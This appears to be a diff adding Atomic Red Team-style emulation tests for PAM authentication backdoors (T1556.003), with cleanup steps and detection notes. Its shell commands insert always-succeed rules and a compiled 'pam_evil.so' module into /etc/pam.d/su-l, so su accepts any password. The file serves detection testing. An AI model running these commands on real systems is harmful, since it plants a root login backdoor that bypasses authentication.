@@ -1,0 +1,137 @@
+attack_technique: T1556.003
+display_name: 'Modify Authentication Process: Pluggable Authentication Modules'
+tactics:
+  - persistence
+  - credential-access
+  - defense-impairment
+description: Adversaries change PAM configuration or add PAM modules so that logins succeed with any password, or
+  so that passwords are recorded.
+defenses:
+  - File integrity monitoring on /etc/pam.d and PAM module folders.
+  - Alerting on PAM modules outside the distribution's module path.
+tests:
+  - id: 698613d2-8049-4469-84e3-1e23ef8afc03
+    name: Always-succeed PAM module built and added to su-l
+    description: Builds ART's pam_evil.so, whose authenticate call always succeeds, and inserts 'auth sufficient <module>'
+      as the first line of /etc/pam.d/su-l, so su - accepts any password.
+    source:
+      type: art
+      art_guid: 65208808-3125-4a2e-8389-a0a00e9ab326
+      art_name: Malicious PAM module
+      changes: The PAM file is saved byte for byte in a root-only folder and copied back exactly, then compared (ART
+        deletes matching lines with sed); the backdoor is live only while the test runs, so run it on lab hosts; success
+        checks the rule is the file's first line. The module is built in a root-only folder instead of /tmp, where
+        another user could plant a file of that name first.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      path_to_pam_conf:
+        description: PAM file.
+        type: path
+        default: /etc/pam.d/su-l
+      index:
+        description: Line to insert at.
+        type: integer
+        default: '1'
+    dependencies:
+      - tool: art-t1556-003-pam-evil
+      - check: '[ "$(id -u)" -eq 0 ]'
+        shell: sh
+        description: Running as root
+      - check: '[ -f "#{path_to_pam_conf}" ] && [ -f /usr/include/security/pam_modules.h ] && command -v gcc >/dev/null
+          2>&1'
+        shell: sh
+        description: The PAM file exists, and the PAM headers and gcc are installed
+    execute:
+      shell: sh
+      command: |
+        mkdir -p /var/tmp/simtest-T1556.003 && chmod 700 /var/tmp/simtest-T1556.003
+        cp -p "#{path_to_pam_conf}" /var/tmp/simtest-T1556.003/pam.orig
+        gcc -shared -fPIC -o /var/tmp/simtest-T1556.003/pam_evil.so "#{tool:art-t1556-003-pam-evil}" || exit 1
+        sed -i "#{index}s,^,auth sufficient /var/tmp/simtest-T1556.003/pam_evil.so\n,g" "#{path_to_pam_conf}" || exit 1
+        [ "$(sed -n "#{index}p" "#{path_to_pam_conf}")" = "auth sufficient /var/tmp/simtest-T1556.003/pam_evil.so" ] || exit 1
+    success_criteria: 'The module exists and its rule is line #{index} of the PAM file.'
+    cleanup:
+      shell: sh
+      command: |
+        if [ -e /var/tmp/simtest-T1556.003/pam.orig ]; then cp -p /var/tmp/simtest-T1556.003/pam.orig "#{path_to_pam_conf}" && cmp -s /var/tmp/simtest-T1556.003/pam.orig "#{path_to_pam_conf}" && rm -rf /var/tmp/simtest-T1556.003; fi
+      verify: '[ ! -e /var/tmp/simtest-T1556.003 ] && ! grep -q -e pam_succeed_if.so.uid.\>=.0 -e simtest-T1556.003
+        "#{path_to_pam_conf}"'
+    analyst_notes:
+      triage: Changes to files in /etc/pam.d (especially new 'sufficient' lines near the top), pam_succeed_if with
+        always-true conditions, and PAM modules loaded from outside the system module folders (/tmp, home folders).
+      false_positives: Configuration management changes PAM files; check the change record and the module path.
+    references:
+      - https://attack.mitre.org/techniques/T1556/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1556.003/T1556.003.yaml
+
+  - id: bdfe2288-2e92-433b-9e24-a0319792c851
+    name: Always-succeed PAM rule inserted into su-l
+    description: 'Inserts ''auth sufficient pam_succeed_if.so uid >= 0'' as the first line of /etc/pam.d/su-l, so
+      su - accepts any password: an authentication backdoor.'
+    source:
+      type: art
+      art_guid: 4b9dde80-ae22-44b1-a82a-644bf009eb9c
+      art_name: Malicious PAM rule
+      changes: The PAM file is saved byte for byte in a root-only folder and copied back exactly, then compared (ART
+        deletes matching lines with sed); the backdoor is live only while the test runs, so run it on lab hosts; success
+        checks the rule is the file's first line.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      path_to_pam_conf:
+        description: PAM file.
+        type: path
+        default: /etc/pam.d/su-l
+      pam_rule:
+        description: Rule to insert.
+        type: string
+        default: auth sufficient pam_succeed_if.so uid >= 0
+      index:
+        description: Line to insert at.
+        type: integer
+        default: '1'
+    dependencies:
+      - check: '[ "$(id -u)" -eq 0 ]'
+        shell: sh
+        description: Running as root
+      - check: '[ -f "#{path_to_pam_conf}" ]'
+        shell: sh
+        description: The PAM file exists
+    execute:
+      shell: sh
+      command: |
+        mkdir -p /var/tmp/simtest-T1556.003 && chmod 700 /var/tmp/simtest-T1556.003
+        cp -p "#{path_to_pam_conf}" /var/tmp/simtest-T1556.003/pam.orig
+        sed -i "#{index}s,^,#{pam_rule}\n,g" "#{path_to_pam_conf}" || exit 1
+        [ "$(sed -n "#{index}p" "#{path_to_pam_conf}")" = "#{pam_rule}" ] || exit 1
+    success_criteria: 'The rule is line #{index} of the PAM file.'
+    cleanup:
+      shell: sh
+      command: |
+        if [ -e /var/tmp/simtest-T1556.003/pam.orig ]; then cp -p /var/tmp/simtest-T1556.003/pam.orig "#{path_to_pam_conf}" && cmp -s /var/tmp/simtest-T1556.003/pam.orig "#{path_to_pam_conf}" && rm -rf /var/tmp/simtest-T1556.003; fi
+      verify: '[ ! -e /var/tmp/simtest-T1556.003 ] && ! grep -q -e pam_succeed_if.so.uid.\>=.0 -e simtest-T1556.003
+        "#{path_to_pam_conf}"'
+    analyst_notes:
+      triage: Changes to files in /etc/pam.d (especially new 'sufficient' lines near the top), pam_succeed_if with
+        always-true conditions, and PAM modules loaded from outside the system module folders (/tmp, home folders).
+      false_positives: Configuration management changes PAM files; check the change record and the module path.
+    references:
+      - https://attack.mitre.org/techniques/T1556/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1556.003/T1556.003.yaml
